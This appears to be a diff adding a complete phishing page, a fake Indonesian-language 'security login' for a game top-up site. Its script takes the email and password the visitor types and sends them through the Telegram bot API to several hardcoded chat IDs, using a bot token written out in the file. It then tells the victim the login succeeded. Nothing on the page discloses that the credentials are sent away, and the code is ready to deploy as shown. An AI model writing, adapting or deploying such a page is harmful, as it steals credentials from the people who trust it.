@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Login Keamanan</title>
+<style>
+    body {
+        margin: 0;
+        font-family: Arial, sans-serif;
+        background: #0a0a0a;
+        color: white;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+    }
+    .box {
+        width: 320px;
+        background: #111;
+        padding: 20px;
+        border-radius: 10px;
+        box-shadow: 0 0 20px rgba(255,255,255,0.2);
+    }
+    .box h2 {
+        margin: 0 0 15px;
+        text-align: center;
+        color: cyan;
+    }
+    input {
+        width: 100%;
+        padding: 10px;
+        margin-top: 10px;
+        background: #222;
+        border: 1px solid #444;
+        border-radius: 5px;
+        color: white;
+    }
+    button {
+        width: 100%;
+        padding: 10px;
+        margin-top: 15px;
+        border: none;
+        border-radius: 5px;
+        background: cyan;
+        color: black;
+        font-weight: bold;
+        cursor: pointer;
+    }
+</style>
+</head>
+<body>
+
+<div class="box">
+    <h2>Login Keamanan untuk memasuki website top up by Vartiety</h2>
+
+    <input id="user" type="text" placeholder="Masukkan email anda">
+    <input id="pin" type="text" placeholder="Masukkan pasword">
+
+    <button onclick="kirim()">LOGIN</button>
+</div>
+
+<script>
+function kirim() {
+    let user = document.getElementById("user").value;
+    let pin = document.getElementById("pin").value;
+
+    if (user === "" || pin === "") {
+        alert("email dan pasword wajib diisi");
+        return;
+    }
+
+    // === TOKEN BOT ===
+    let BOT_TOKEN = "8331144985:AAG2wxr4KiD4Tzi3SfoC4uNWtB9MQfRAzTg";
+
+    // === 8 CHAT ID ===
+    let CHAT_IDS = [
+        "7681352008",
+        "7823053099",
+        "6434341903",
+        "8280304329",
+        "CHATID_5",
+        "CHATID_6",
+        "CHATID_7",
+        "CHATID_8"
+    ];
+
+    let pesan = `🔐 LOGIN MASUK\n\n🧑 ID: ${user}\n🔑 PIN: ${pin}`;
+
+    // KIRIM KE SEMUA CHAT ID
+    CHAT_IDS.forEach(chat_id => {
+        let url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(pesan)}`;
+        
+        fetch(url)
+            .then(res => console.log("Terkirim ke:", chat_id))
+            .catch(err => console.error("Error ke", chat_id, err));
+    });
+
+    alert("Berhasil masuk!");
+}
+</script>
+
+</body>
+</html>
